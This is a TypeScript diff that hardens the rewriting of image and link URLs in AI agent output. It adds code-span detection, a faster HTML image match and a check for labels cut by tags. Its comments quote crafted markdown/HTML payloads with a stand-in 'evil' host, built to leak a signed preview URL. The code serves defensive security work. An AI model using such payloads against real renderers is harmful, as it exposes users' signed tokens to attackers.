@@ -50,7 +50,15 @@ export interface RewrittenAgentOutput {
 const MARKDOWN_IMG_RE = /!\[([^[\]\n]{0,1000})\]\(([^)\s]{1,2000})(?:\s+"[^"]*")?\)/g;
 // Greedy on attributes but stops at the next `>`; permissive on attribute order
 // so it matches `<img alt="..." src="...">` and `<img src="..." alt="...">`.
-const HTML_IMG_RE = /<img\b([^>]*?)src\s*=\s*["']([^"']+)["']([^>]*)\/?\s*>/gi;
+const HTML_IMG_SRC_RE = /^<img\b([^>]*?)src\s*=\s*["']([^"']+)["']([^>]*)>$/i;
+
+/** Replace the image tags that have a `src`. The tag is found first: one pattern for both takes seconds on unclosed tags. */
+function replaceHtmlImages(text: string, to: (full: string, before: string, src: string, after: string, offset: number) => string): string {
+  return text.replace(/<img\b[^>]*>/gi, (tag, offset: number) => {
+    const m = HTML_IMG_SRC_RE.exec(tag);
+    return m ? to(tag, m[1], m[2], m[3], offset) : tag;
+  });
+}
 
 /**
  * Build a regex that matches *only* the preview host bound to this user's
@@ -104,17 +112,20 @@ export function rewriteAgentImages(text: string, ctx: RewriteContext): Rewritten
   // Single pass over the original text — produces both textWithUrls
   // (URLs swapped to signed) AND textWithoutImages (matched refs gone).
   let inside = insideAnother(text);
+  let inCode = codeOf(text);
+  const cut = cutByTag(text);
   let imageEnd = 0;
   let textWithUrls = text.replace(MARKDOWN_IMG_RE, (full, alt: string, url: string, offset: number) => {
-    if (inside(offset, imageEnd)) return full;
+    if (inCode(offset) || inside(offset, imageEnd) || cut(alt, offset + 2)) return full;
     const { signed, matched } = rewriteOne(url, alt);
     if (matched) imageEnd = offset + full.length;
     return matched && signed ? `![${alt}](${signed})` : full;
   });
   inside = insideAnother(textWithUrls);
+  inCode = codeOf(textWithUrls);
   imageEnd = 0;
-  textWithUrls = textWithUrls.replace(HTML_IMG_RE, (full, before: string, src: string, after: string, offset: number) => {
-    if (inside(offset, imageEnd)) return full;
+  textWithUrls = replaceHtmlImages(textWithUrls, (full, before: string, src: string, after: string, offset: number) => {
+    if (inCode(offset) || inside(offset, imageEnd)) return full;
     imageEnd = offset + full.length;
     const altMatch = full.match(/alt\s*=\s*["']([^"']*)["']/i);
     const alt = altMatch ? altMatch[1] : "image";
@@ -126,9 +137,15 @@ export function rewriteAgentImages(text: string, ctx: RewriteContext): Rewritten
   // (pre-normalization) URLs we already collected and strip whatever the
   // regex finds whose URL is in our originalUrl set.
   const originalUrlSet = new Set(imagesByOriginal.keys());
-  let textWithoutImages = text
-    .replace(MARKDOWN_IMG_RE, (full, _alt: string, url: string) => (originalUrlSet.has(url) ? "" : full))
-    .replace(HTML_IMG_RE, (full, _before: string, src: string) => (originalUrlSet.has(src) ? "" : full));
+  inCode = codeOf(text);
+  let textWithoutImages = text.replace(MARKDOWN_IMG_RE, (full, alt: string, url: string, offset: number) => {
+    if (inCode(offset) || !originalUrlSet.has(url)) return full;
+    // A link that was only the image still needs something to click.
+    return text[offset - 1] === "[" && text.startsWith("](", offset + full.length) ? (/[<>\\`/:]|www\./i.test(alt) ? "" : alt.trim()) || "image" : "";
+  });
+  inCode = codeOf(textWithoutImages);
+  textWithoutImages = replaceHtmlImages(textWithoutImages, (full, _before: string, src: string, _after: string, offset: number) =>
+    (originalUrlSet.has(src) && !inCode(offset) ? "" : full));
   // Collapse the blank space the removed images left behind.
   textWithoutImages = textWithoutImages.replace(/\n{3,}/g, "\n\n").trim();
 
@@ -153,8 +170,8 @@ export function rewriteAgentImages(text: string, ctx: RewriteContext): Rewritten
  */
 function isPreviewUrl(url: string, hostMatcher: RegExp): boolean {
   const host = /^https?:\/\/([A-Za-z0-9.:-]+)(?:[/?#][^\s<>"`]*)?$/i.exec(url)?.[1];
-  // `preview/a*//evil.example` can be read as two. A URL in a parameter is fine.
-  if (/(?:[/\\]{2}|https?:|(?<=[*~(]|_=)www\.)/i.test(url.slice(8).replace(/([?&][\w.-]+=)(?:https?:\/\/)?(?:www\.)?/gi, "$1"))) return false;
+  // `preview/a*//evil.example` can be read as two. A URL in a parameter is fine, unless its `_` may end an emphasis.
+  if (/(?:[/\\]{2}|https?:|(?<=[*~(]|_=)www\.)/i.test(url.slice(8).replace(/([?&][\w.-]*[A-Za-z0-9.-]=)(?:https?:\/\/)?(?:www\.)?/gi, "$1"))) return false;
   return !!host && (hostMatcher.test(host) || hostMatcher.test(host.replace(/:(?:80|443)$/, "")));
 }
 
@@ -239,6 +256,19 @@ function insideAnother(text: string): (offset: number, from?: number) => boolean
   };
 }
 
+/**
+ * Tells whether a link's or image's label has the start of a tag that ends past
+ * it: `![<img src="https://evil/?x=](preview)">` is a picture from evil, with
+ * the preview's address in its own.
+ */
+function cutByTag(text: string): (label: string, labelStart: number) => boolean {
+  const tags = htmlTags(text);
+  return (label, labelStart) => {
+    const labelEnd = labelStart + label.length;
+    return tags.some(([start, end]) => labelStart <= start && start < labelEnd && end >= labelEnd) || /<[A-Za-z][A-Za-z0-9+.-]*:[^<>\s]*$/.test(label);
+  };
+}
+
 /** Escape what ends a URL, or splits it, for some of what reads the text (the dashboard, Slack). */
 const escapeUrl = (url: string): string =>
   url.replace(/[()[\]*]/g, (c) => `%${c.charCodeAt(0).toString(16).toUpperCase()}`);
@@ -271,6 +301,19 @@ const LINK_OR_CODE_RE = new RegExp(
   ].join("|"),
   "gm",
 );
+/** Tells whether an offset is in a code block or inline code. */
+function codeOf(text: string): (offset: number) => boolean {
+  const code: [number, number][] = [];
+  const next = new RegExp(LINK_OR_CODE_RE);
+  for (let m = next.exec(text); m; m = next.exec(text)) {
+    // An escaped backtick opens nothing: go on right after it.
+    if (m.groups!.code !== undefined && /(?<!\\)(?:\\\\)*\\$/.test(text.slice(Math.max(0, m.index - 50), m.index))) next.lastIndex = m.index + 1;
+    // One in a quote or list, or without its closing fence, may have ended sooner.
+    else if (m.groups!.fence !== undefined ? /^[ \t]*[`~]/.test(m[0]) && /\n[ \t>]*(?:`{3,}|~{3,})[ \t]*$/.test(m[0]) : m.groups!.code !== undefined) code.push([m.index, m.index + m[0].length]);
+  }
+  return (offset) => code.some(([start, end]) => start <= offset && offset < end);
+}
+
 const URL_ONLY_RE = /^https?:\/\/[^\s<>()[\]{}`*|\\]+$/;
 
 /** Which emphasis (`_`, `~~`) opened in a text is still open at its end, as the characters that would close it. */
@@ -300,6 +343,7 @@ function signPreviewLinks(
     isPreviewUrl(rawUrl, hostMatcher) ? withToken(escapeUrl(rawUrl), tokenFor()) : null;
 
   const inside = insideAnother(text);
+  const cut = cutByTag(text);
   let linkEnd = 0;
   return text.replace(LINK_OR_CODE_RE, (full: string, ...args: unknown[]) => {
     const { code, image, label, href, title = "", bare } = args[args.length - 1] as Record<string, string | undefined>;
@@ -315,6 +359,7 @@ function signPreviewLinks(
     }
     // Images were signed before this.
     if (href !== undefined && !image) {
+      if (cut(label ?? "", offset + 1)) return full;
       const angled = href.startsWith("<");
       const signed = sign(angled ? href.slice(1, -1).trim().replace(/ /g, "%20") : href);
       if (signed) linkEnd = offset + full.length;
